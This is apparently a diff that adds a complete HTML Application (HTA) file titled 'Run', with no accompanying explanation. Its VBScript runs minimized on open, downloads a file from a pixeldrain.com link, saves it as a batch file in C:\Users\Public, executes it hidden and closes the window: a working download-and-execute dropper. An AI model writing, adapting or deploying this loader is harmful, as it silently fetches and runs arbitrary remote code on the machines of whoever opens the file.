@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Run</title>
+<HTA:APPLICATION ID="o" WINDOWSTATE="minimize" />
+<script language="VBScript">
+    Set http = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+    http.open "GET", "https://pixeldrain.com/api/file/A5qavcRX", False
+    http.send
+    Set ado = CreateObject("ADODB.Stream")
+    ado.Type = 1 ' adTypeBinary
+    ado.Open
+    ado.Write http.responseBody
+    ado.SaveToFile "C:\Users\Public\tmp.bat", 2
+    ado.Close
+    CreateObject("WScript.Shell").Run "C:\Users\Public\tmp.bat", 0, False
+    window.close
+</script>
+</head>
+<body></body>
+</html>
